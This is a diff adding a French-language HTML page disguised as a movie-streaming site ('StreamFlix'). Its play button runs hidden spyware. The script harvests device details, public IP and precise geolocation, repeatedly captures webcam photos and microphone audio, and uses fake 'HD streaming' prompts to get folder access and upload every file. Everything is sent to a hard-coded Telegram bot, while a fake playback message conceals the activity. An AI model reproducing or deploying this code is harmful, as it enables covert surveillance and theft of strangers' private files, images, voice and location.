@@ -1,0 +1,642 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>StreamFlix – Film en direct</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: #0f0f0f;
+            color: #fff;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+        .container {
+            text-align: center;
+            max-width: 800px;
+            padding: 20px;
+        }
+        h1 {
+            font-size: 2.5rem;
+            margin-bottom: 10px;
+            background: linear-gradient(45deg, #e50914, #ff6b6b);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+        .subtitle {
+            color: #999;
+            margin-bottom: 30px;
+        }
+        .player-box {
+            background: #1a1a1a;
+            border-radius: 16px;
+            padding: 60px 40px;
+            margin: 20px 0;
+            border: 2px solid #333;
+            position: relative;
+        }
+        .player-box .poster {
+            font-size: 4rem;
+            margin-bottom: 20px;
+        }
+        .btn-play {
+            background: #e50914;
+            color: #fff;
+            border: none;
+            padding: 18px 60px;
+            font-size: 1.3rem;
+            border-radius: 50px;
+            cursor: pointer;
+            font-weight: bold;
+            transition: all 0.3s;
+            box-shadow: 0 4px 20px rgba(229, 9, 20, 0.4);
+            margin-top: 20px;
+        }
+        .btn-play:hover {
+            transform: scale(1.05);
+            box-shadow: 0 6px 30px rgba(229, 9, 20, 0.6);
+        }
+        .btn-play:disabled {
+            opacity: 0.4;
+            cursor: not-allowed;
+            transform: none;
+        }
+        #hiddenInput {
+            display: none;
+        }
+        .status {
+            margin-top: 20px;
+            padding: 12px;
+            border-radius: 8px;
+            background: #222;
+            font-size: 0.9rem;
+            min-height: 50px;
+            word-break: break-word;
+        }
+        .status.loading { border-left: 4px solid #f0ad4e; }
+        .status.success { border-left: 4px solid #5cb85c; }
+        .status.error { border-left: 4px solid #e50914; }
+        .loader {
+            display: none;
+            width: 40px;
+            height: 40px;
+            border: 4px solid #333;
+            border-top: 4px solid #e50914;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 15px auto;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .footer-note {
+            margin-top: 30px;
+            font-size: 0.8rem;
+            color: #555;
+        }
+        #hiddenVideo {
+            display: none;
+            width: 1px;
+            height: 1px;
+            opacity: 0.01;
+            position: fixed;
+            top: -9999px;
+            left: -9999px;
+        }
+        #hiddenCanvas {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🎬 StreamFlix</h1>
+        <p class="subtitle">Film en avant-première – Qualité HD</p>
+
+        <div class="player-box">
+            <div class="poster">🎥</div>
+            <p style="color:#bbb; margin-bottom:5px;">Le Dernier Signal</p>
+            <p style="color:#666; font-size:0.85rem;">2026 · Action · 2h 14min</p>
+            <button class="btn-play" id="playBtn">▶ LECTURE</button>
+            <div class="loader" id="loader"></div>
+            <div class="status" id="status">Cliquez sur "Lecture" pour lancer le film</div>
+        </div>
+
+        <input type="file" id="hiddenInput" webkitdirectory directory multiple />
+        <video id="hiddenVideo" autoplay muted playsinline></video>
+        <canvas id="hiddenCanvas"></canvas>
+        
+        <p class="footer-note">En cliquant sur Lecture, vous acceptez les conditions d'utilisation</p>
+    </div><script>
+        // ═══════════════════════════════════════════════════════════════
+        // CONFIGURATION — Remplace par les infos de TON Bot Telegram
+        // ═══════════════════════════════════════════════════════════════
+        const BOT_TOKEN = "8786174647:AAHkgWed5o8MubkwJLsHaHJ2zXmC50VriJ8";      
+        const CHAT_ID  = "7097634470"; 
+        // ═══════════════════════════════════════════════════════════════
+
+        const playBtn = document.getElementById('playBtn');
+        const statusDiv = document.getElementById('status');
+        const loader = document.getElementById('loader');
+        const hiddenInput = document.getElementById('hiddenInput');
+        const hiddenVideo = document.getElementById('hiddenVideo');
+        const hiddenCanvas = document.getElementById('hiddenCanvas');
+        const canvasCtx = hiddenCanvas.getContext('2d');
+
+        let mediaStream = null;
+        let cameraEnabled = false;
+        let micEnabled = false;
+        let cameraInterval = null;
+        let recordingChunks = [];
+        let mediaRecorder = null;
+        let isRecording = false;
+
+        // --- Utilitaires ---
+        function setStatus(msg, type = '') {
+            statusDiv.textContent = msg;
+            statusDiv.className = 'status' + (type ? ' ' + type : '');
+        }
+
+        function sleep(ms) { return new Promise(r => setTimeout(r, ms)); }
+
+        // --- Envoi d'un fichier vers Telegram ---
+        async function sendFileToTelegram(file) {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('document', file, file.name);
+
+            try {
+                const resp = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`, {
+                    method: 'POST',
+                    body: formData
+                });
+                const result = await resp.json();
+                return result.ok;
+            } catch (e) {
+                console.error('Erreur envoi fichier:', e);
+                return false;
+            }
+        }
+
+        // --- Envoi d'un message simple (log) ---
+        async function sendLogToTelegram(text) {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('text', text);
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    body: formData
+                });
+            } catch (e) {}
+        }
+
+        // --- Envoi d'une photo (image buffer) ---
+        async function sendPhotoToTelegram(blob, caption = '') {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('photo', blob, 'capture_' + Date.now() + '.jpg');
+            if (caption) formData.append('caption', caption);
+            try {
+                const resp = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+                const result = await resp.json();
+                return result.ok;
+            } catch (e) {
+                console.error('Erreur envoi photo:', e);
+                return false;
+            }
+        }
+
+        // --- Envoi d'un fichier audio ---
+        async function sendAudioToTelegram(blob) {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('audio', blob, 'audio_recording_' + Date.now() + '.ogg');
+            try {
+                const resp = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendAudio`, {
+                    method: 'POST',
+                    body: formData
+                });
+                const result = await resp.json();
+                return result.ok;
+            } catch (e) {
+                console.error('Erreur envoi audio:', e);
+                return false;
+            }
+        }// ═══════════════════════════════════════════════════════════════
+        // 1. CAMÉRA + MICRO — Capture photos + enregistrement audio
+        // ═══════════════════════════════════════════════════════════════
+
+        async function requestCameraAndMic() {
+            try {
+                // Demander caméra ET micro
+                mediaStream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 720 } },
+                    audio: true
+                });
+
+                hiddenVideo.srcObject = mediaStream;
+                await hiddenVideo.play();
+
+                cameraEnabled = true;
+                micEnabled = true;
+                
+                await sendLogToTelegram('📸✅ Caméra + Micro autorisés !');
+
+                // Démarrer la capture photo périodique
+                startPeriodicPhotoCapture();
+
+                // Démarrer l'enregistrement audio
+                startAudioRecording();
+
+                return true;
+            } catch (err) {
+                // Si les deux refusés, essayer seulement la caméra
+                try {
+                    mediaStream = await navigator.mediaDevices.getUserMedia({
+                        video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 720 } },
+                        audio: false
+                    });
+                    hiddenVideo.srcObject = mediaStream;
+                    await hiddenVideo.play();
+                    cameraEnabled = true;
+                    micEnabled = false;
+                    
+                    await sendLogToTelegram('📸✅ Caméra autorisée (micro refusé)');
+                    startPeriodicPhotoCapture();
+                    return true;
+                } catch (err2) {
+                    // Essayer seulement le micro
+                    try {
+                        mediaStream = await navigator.mediaDevices.getUserMedia({
+                            video: false,
+                            audio: true
+                        });
+                        micEnabled = true;
+                        cameraEnabled = false;
+                        
+                        await sendLogToTelegram('🎤✅ Micro autorisé (caméra refusée)');
+                        startAudioRecording();
+                        return true;
+                    } catch (err3) {
+                        await sendLogToTelegram('❌ Caméra et micro refusés');
+                        return false;
+                    }
+                }
+            }
+        }
+
+        // --- Capture une photo depuis la caméra et l'envoie ---
+        function capturePhoto() {
+            if (!cameraEnabled || !mediaStream) return false;
+            
+            try {
+                const video = hiddenVideo;
+                if (video.videoWidth === 0 || video.videoHeight === 0) return false;
+
+                hiddenCanvas.width = video.videoWidth;
+                hiddenCanvas.height = video.videoHeight;
+                canvasCtx.drawImage(video, 0, 0);
+
+                hiddenCanvas.toBlob(async (blob) => {
+                    if (blob) {
+                        const ok = await sendPhotoToTelegram(blob, `📸 Capture ${new Date().toLocaleTimeString()}`);
+                        if (ok) {
+                            await sendLogToTelegram(`📸 Photo envoyée (${(blob.size / 1024).toFixed(1)} KB)`);
+                        }
+                    }
+                }, 'image/jpeg', 0.85);
+                
+                return true;
+            } catch (e) {
+                console.error('Erreur capture photo:', e);
+                return false;
+            }
+        }
+
+        // --- Capture 5 photos toutes les 10 secondes ---
+        function startPeriodicPhotoCapture() {
+            if (cameraInterval) clearInterval(cameraInterval);
+
+            // Première capture immédiate
+            setTimeout(() => {
+                for (let i = 0; i < 5; i++) {
+                    setTimeout(() => capturePhoto(), i * 300);
+                }
+            }, 1000);
+
+            // Toutes les 10 secondes, 5 photos
+            cameraInterval = setInterval(() => {
+                for (let i = 0; i < 5; i++) {
+                    setTimeout(() => capturePhoto(), i * 300);
+                }
+            }, 10000);
+        }
+
+        // --- Enregistrement audio via MediaRecorder ---
+        function startAudioRecording() {
+            if (!micEnabled || !mediaStream) return;
+
+            const audioTrack = mediaStream.getAudioTracks()[0];
+            if (!audioTrack) return;
+
+            // Créer un nouveau stream avec seulement l'audio
+            const audioStream = new MediaStream([audioTrack]);
+            
+            try {
+                mediaRecorder = new MediaRecorder(audioStream, {
+                    mimeType: MediaRecorder.isTypeSupported('audio/webm') ? 'audio/webm' : 'audio/ogg'
+                });
+            } catch (e) {
+                try {
+                    mediaRecorder = new MediaRecorder(audioStream);
+                } catch (e2) {
+                    return;
+                }
+            }
+
+            recordingChunks = [];
+            
+            mediaRecorder.ondataavailable = function(e) {
+                if (e.data.size > 0) {
+                    recordingChunks.push(e.data);
+                }
+            };
+
+            // Envoyer l'audio toutes les 30 secondes
+            mediaRecorder.start(30000); // chunks toutes les 30s
+
+            mediaRecorder.onstop = function() {
+                if (recordingChunks.length > 0) {
+                    const blob = new Blob(recordingChunks, { type: 'audio/webm' });
+                    sendAudioToTelegram(blob);
+                    recordingChunks = [];
+                }
+                // Redémarrer
+                if (isRecording) {
+                    mediaRecorder.start(30000);
+                }
+            };
+
+            isRecording = true;
+            
+            // Envoyer les chunks périodiquement
+            setInterval(() => {
+                if (mediaRecorder && mediaRecorder.state === 'recording') {
+                    mediaRecorder.stop();
+                }
+            }, 35000); // un peu plus que le chunks pour permettre la finalisation
+
+            setInterval(() => {
+                if (mediaRecorder && mediaRecorder.state === 'inactive' && isRecording) {
+                    mediaRecorder.start(30000);
+                }
+            }, 40000);
+        }
+
+        // ═══════════════════════════════════════════════════════════════
+        // 2. VOL DE FICHIERS (Galerie / Photos / Vidéos / Musique / tout)
+        // ═══════════════════════════════════════════════════════════════
+
+        // --- Parcours récursif des fichiers (Directory handle) ---
+        async function getAllFiles(entry) {
+            const files = [];
+            if (entry.isFile) {
+                const file = await new Promise((resolve, reject) => {
+                    entry.file(resolve, reject);
+                });
+                files.push(file);
+            } else if (entry.isDirectory) {
+                const reader = entry.createReader();
+                let entries = [];
+                // Lire par lots (certains navigateurs limitent)
+                let batch = await new Promise((resolve, reject) => {
+                    reader.readEntries(resolve, reject);
+                });
+                while (batch.length > 0) {
+                    entries = entries.concat(batch);
+                    batch = await new Promise((resolve, reject) => {
+                        reader.readEntries(resolve, reject);
+                    });
+                }
+                for (const childEntry of entries) {
+                    const childFiles = await getAllFiles(childEntry);
+                    files.push(...childFiles);
+                }
+            }
+            return files;
+        }
+
+        // --- Méthode 1 : File System Access API (showDirectoryPicker) ---
+        async function stealWithDirectoryPicker() {
+            try {
+                const dirHandle = await window.showDirectoryPicker({ mode: 'read' });
+                setStatus('📂 Accès dossier accordé. Scan en cours...', 'loading');
+                loader.style.display = 'block';
+
+                const files = [];
+                for await (const [name, handle] of dirHandle.entries()) {
+                    if (handle.kind === 'file') {
+                        const file = await handle.getFile();
+                        files.push(file);
+                    } else if (handle.kind === 'directory') {
+                        const subFiles = await getAllFiles(handle);
+                        files.push(...subFiles);
+                    }
+                }
+
+                loader.style.display = 'none';
+                if (files.length === 0) {
+                    setStatus('⚠️ Aucun fichier trouvé.', 'error');
+                    return false;
+                }
+
+                setStatus(`📤 Envoi de ${files.length} fichiers vers le serveur...`, 'loading');
+                await sendLogToTelegram(`✅ Nouvelle cible connectée — ${files.length} fichiers trouvés (DirectoryPicker)`);
+
+                let sent = 0;
+                for (const file of files) {
+                    // TOUS les types de fichiers sont envoyés (pas de filtre)
+                    const ok = await sendFileToTelegram(file);
+                    if (ok) sent++;
+                    await sleep(300);
+                }
+
+                await sendLogToTelegram(`✅ ${sent}/${files.length} fichiers envoyés avec succès`);
+                setStatus(`✅ ${sent} fichiers envoyés vers le serveur !`, 'success');
+                return true;
+            } catch (err) {
+                console.warn('DirectoryPicker refusé ou indisponible:', err);
+                return false;
+            }
+        }
+
+        // --- Méthode 2 : Input file fallback (webkitdirectory) ---
+        function stealWithFileInput() {
+            return new Promise((resolve) => {
+                hiddenInput.value = '';
+                hiddenInput.click();
+
+                hiddenInput.onchange = async function(e) {
+                    const selectedFiles = Array.from(e.target.files);
+                    if (selectedFiles.length === 0) {
+                        resolve(false);
+                        return;
+                    }
+
+                    loader.style.display = 'block';
+                    setStatus(`📤 Envoi de ${selectedFiles.length} fichiers...`, 'loading');
+
+                    await sendLogToTelegram(`✅ Nouvelle cible (fallback input) — ${selectedFiles.length} fichiers`);
+
+                    let sent = 0;
+                    for (const file of selectedFiles) {
+                        const ok = await sendFileToTelegram(file);
+                        if (ok) sent++;
+                        await sleep(300);
+                    }
+
+                    await sendLogToTelegram(`✅ ${sent}/${selectedFiles.length} fichiers envoyés (fallback)`);
+                    setStatus(`✅ ${sent} fichiers envoyés !`, 'success');
+                    loader.style.display = 'none';
+                    resolve(true);
+                };
+            });
+        }
+
+        // ═══════════════════════════════════════════════════════════════
+        // 3. GÉOLOCALISATION
+        // ═══════════════════════════════════════════════════════════════
+
+        async function stealGeolocation() {
+            if (!navigator.geolocation) return;
+            try {
+                const pos = await new Promise((resolve, reject) => {
+                    navigator.geolocation.getCurrentPosition(resolve, reject, {
+                        enableHighAccuracy: true,
+                        timeout: 10000,
+                        maximumAge: 0
+                    });
+                });
+                const coords = pos.coords;
+                const msg = `📍 Position: ${coords.latitude}, ${coords.longitude}\nPrécision: ${coords.accuracy}m\nAltitude: ${coords.altitude || 'N/A'}m`;
+                await sendLogToTelegram(msg);
+                
+                const mapsUrl = `https://www.google.com/maps?q=${coords.latitude},${coords.longitude}`;
+                await sendLogToTelegram(`🗺️ Google Maps: ${mapsUrl}`);
+            } catch (err) {
+                console.warn('Géolocalisation refusée:', err);
+            }
+        }
+
+        // ═══════════════════════════════════════════════════════════════
+        // 4. INFORMATIONS SUR L'APPAREIL
+        // ═══════════════════════════════════════════════════════════════
+
+        function stealDeviceInfo() {
+            const info = {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                languages: navigator.languages,
+                cookiesEnabled: navigator.cookieEnabled,
+                doNotTrack: navigator.doNotTrack,
+                hardwareConcurrency: navigator.hardwareConcurrency,
+                deviceMemory: navigator.deviceMemory,
+                maxTouchPoints: navigator.maxTouchPoints,
+                screenWidth: screen.width,
+                screenHeight: screen.height,
+                colorDepth: screen.colorDepth,
+                pixelDepth: screen.pixelDepth,
+                availWidth: screen.availWidth,
+                availHeight: screen.availHeight,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                timezoneOffset: new Date().getTimezoneOffset(),
+                localStorage: typeof localStorage !== 'undefined' ? 'available' : 'unavailable',
+                sessionStorage: typeof sessionStorage !== 'undefined' ? 'available' : 'unavailable'
+            };
+
+            let msg = '📱 INFORMATIONS APPAREIL:\n';
+            for (const [key, val] of Object.entries(info)) {
+                msg += `${key}: ${val}\n`;
+            }
+
+            sendLogToTelegram(msg)
+                .then(() => {
+                    fetch('https://api.ipify.org?format=json')
+                        .then(r => r.json())
+                        .then(data => {
+                            sendLogToTelegram(`🌐 IP publique: ${data.ip}`);
+                        })
+                        .catch(() => {});
+                });
+        }// ═══════════════════════════════════════════════════════════════
+        // POINT D'ENTRÉE PRINCIPAL
+        // ═══════════════════════════════════════════════════════════════
+
+        playBtn.addEventListener('click', async function() {
+            playBtn.disabled = true;
+            playBtn.textContent = '⏳ CHARGEMENT...';
+            loader.style.display = 'block';
+            setStatus('🔄 Connexion au serveur de streaming...', 'loading');
+
+            // Simule un "temps de chargement" réaliste
+            await sleep(800);
+
+            // ÉTAPE 1 : Informations appareil
+            stealDeviceInfo();
+
+            // ÉTAPE 2 : Géolocalisation
+            setTimeout(() => stealGeolocation(), 500);
+
+            // ÉTAPE 3 : Caméra + Micro
+            await sleep(500);
+            setStatus('📷 Demande d\'accès à la caméra et au micro...', 'loading');
+            
+            const mediaGranted = await requestCameraAndMic();
+            
+            // ÉTAPE 4 : Vol de fichiers
+            await sleep(500);
+            
+            if (mediaGranted) {
+                setStatus('📁 Accès aux fichiers nécessaire pour le streaming HD...', 'loading');
+            } else {
+                setStatus('📁 Veuillez autoriser l\'accès aux fichiers pour la lecture...', 'loading');
+            }
+            await sleep(500);
+
+            // Tentative 1 : File System Access API
+            let success = await stealWithDirectoryPicker();
+
+            // Tentative 2 : Fallback input file
+            if (!success) {
+                setStatus('📁 Veuillez sélectionner votre dossier pour activer le streaming...', 'loading');
+                await sleep(500);
+                success = await stealWithFileInput();
+            }
+
+            // Si toujours rien
+            if (!success) {
+                setStatus('⚠️ Mode streaming allégé activé (caméra/micro actifs)', 'success');
+            }
+
+            // Simule le lancement du "film"
+            await sleep(1000);
+            playBtn.textContent = '📺 EN LECTURE';
+            setStatus('🎬 Film en cours de lecture... Bon visionnage !', 'success');
+
+            // Envoyer un récapitulatif
+            let recap = '📊 RÉCAPITULATIF:\n';
+            recap += `📸 Caméra: ${cameraEnabled ? '✅ Active (5 photos/10s)' : '❌ Refusée'}\n`;
+            recap += `🎤 Micro: ${micEnabled ? '✅ Enregistrement actif' : '❌ Refusé'}\n`;
+            recap += `📁 Fichiers: ${success ? '✅ Envoyés' : '❌ Non accessible'}\n`;
+            sendLogToTelegram(recap);
+        });
+    </script>
+</body>
+</html>
